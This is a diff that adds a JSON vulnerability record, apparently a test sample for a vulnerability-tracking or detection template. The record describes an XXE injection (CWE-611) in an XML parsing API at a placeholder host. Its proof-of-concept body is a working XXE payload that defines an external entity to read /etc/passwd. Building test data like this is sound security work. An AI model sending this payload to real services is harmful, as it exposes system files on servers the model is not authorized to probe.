@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0010",
+  "vuln_type": "xxe",
+  "cwe": "CWE-611",
+  "title": "报文解析接口 XXE 注入",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "api.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://api.example.com/api/parse",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/xml",
+      "Referer": "https://api.example.com/"
+    },
+    "query": {},
+    "body": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+    "client_ip": "203.0.113.19"
+  },
+  "description": "XML 解析未禁用外部实体（兜底模板验证样本）"
+}
